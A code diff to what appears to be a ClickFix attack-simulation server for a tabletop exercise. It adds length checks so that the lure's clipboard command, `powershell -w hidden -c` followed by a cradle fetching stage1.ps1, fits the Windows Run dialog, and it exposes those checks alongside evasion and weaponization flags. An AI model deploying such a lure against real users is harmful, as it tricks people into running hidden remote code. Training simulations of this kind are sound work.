@@ -372,6 +372,68 @@ def _string_break_ps1(text):
 _CRADLE_RE = re.compile(r'let PAYLOAD_COMMAND = `[^`]+`;')
 _STAGE1_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.ps1)""")
 
+# The participant page explicitly instructs users to paste into the Windows
+# Run dialog. Run's edit control is not a general-purpose shell command line;
+# keep a conservative, testable budget instead of assuming cmd.exe semantics.
+RUN_DIALOG_COMMAND_LIMIT = 259
+
+
+def _launch_diagnostics(payload_command):
+    """Describe the supported paste target and length budget for a clipboard value.
+
+    PowerShell and Command Prompt are deliberately not claimed as supported
+    targets: each adds another parser with different quoting and expansion
+    rules. This check catches the Run dialog's practical length constraint;
+    Windows integration tests remain responsible for end-to-end validation.
+    """
+    length = len(payload_command)
+    within_budget = length <= RUN_DIALOG_COMMAND_LIMIT
+    if within_budget:
+        message = (
+            f'Windows Run command is {length}/{RUN_DIALOG_COMMAND_LIMIT} characters; '
+            'end-to-end Windows validation is still required.'
+        )
+    else:
+        message = (
+            f'Windows Run command is {length}/{RUN_DIALOG_COMMAND_LIMIT} characters '
+            'and may be truncated. This configuration is not Run-compatible.'
+        )
+    return {
+        'target': 'windows-run',
+        'command_length': length,
+        'command_limit': RUN_DIALOG_COMMAND_LIMIT,
+        'within_budget': within_budget,
+        'validated': False,
+        'message': message,
+        'unsupported_targets': ['cmd', 'windows-powershell', 'powershell-7'],
+    }
+
+
+def _current_launch_diagnostics():
+    """Return launch metadata for the clipboard command currently being served."""
+    index = ROOT / 'index.html'
+    fallback = {
+        'target': 'windows-run',
+        'command_length': 0,
+        'command_limit': RUN_DIALOG_COMMAND_LIMIT,
+        'within_budget': False,
+        'validated': False,
+        'unsupported_targets': ['cmd', 'windows-powershell', 'powershell-7'],
+    }
+    if not index.exists():
+        return {
+            **fallback,
+            'message': 'Participant page is unavailable; launch compatibility is unknown.',
+        }
+    match = _CRADLE_RE.search(index.read_text())
+    if not match:
+        return {
+            **fallback,
+            'message': 'Clipboard command was not found; launch compatibility is unknown.',
+        }
+    payload_command = match.group().split('`', 2)[1]
+    return _launch_diagnostics(payload_command)
+
 
 def _apply_cradle_evasion():
     """Rewrite the clipboard cradle in the participant page for the current evasion flags."""
@@ -394,13 +456,15 @@ def _apply_cradle_evasion():
     else:
         _remove_stage1_hta()
         cmd = _build_cradle_command(url)
-        # The ClickFix attack flow pastes into the Run dialog, which goes
-        # through cmd.exe — no $ interpolation.  Using -c keeps the command
-        # short enough for the Run dialog's character limit; -enc produces
-        # a long base64 blob that the Run dialog silently truncates.
+        # The participant flow supports the Windows Run dialog only. Run
+        # launches the executable directly; it does not provide cmd.exe or
+        # parent-PowerShell parsing semantics. Keep the command measurable
+        # and report an explicit warning when it exceeds the Run budget.
         new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
     html = html[:m.start()] + new_line + html[m.end():]
     index.write_text(html)
+    launch = _launch_diagnostics(new_line.split('`', 2)[1])
+    print(f"[launch] {launch['message']}", flush=True)
 
 
 def _obfuscate_cradle_download(url):
@@ -897,10 +961,12 @@ class Handler(BaseHTTPRequestHandler):
             self.send(json.dumps({
                 'level': _evasion_level(),
                 'flags': dict(_evasion_flags),
+                'launch': _current_launch_diagnostics(),
             }).encode(), 'application/json')
         elif route == '/api/weaponization':
             self.send(json.dumps({
                 'flags': dict(_weapon_flags),
+                'launch': _current_launch_diagnostics(),
             }).encode(), 'application/json')
         elif route == '/api/config':
             self.send(json.dumps(get_config()).encode(), 'application/json')
@@ -1001,6 +1067,7 @@ class Handler(BaseHTTPRequestHandler):
                 'ok': True,
                 'level': _evasion_level(),
                 'flags': dict(_evasion_flags),
+                'launch': _current_launch_diagnostics(),
             }).encode(), 'application/json')
         elif route == '/api/weaponization':
             length = int(self.headers.get('Content-Length', 0))
@@ -1028,6 +1095,7 @@ class Handler(BaseHTTPRequestHandler):
             self.send(json.dumps({
                 'ok': True,
                 'flags': dict(_weapon_flags),
+                'launch': _current_launch_diagnostics(),
             }).encode(), 'application/json')
         else:
             self.send_error(404)
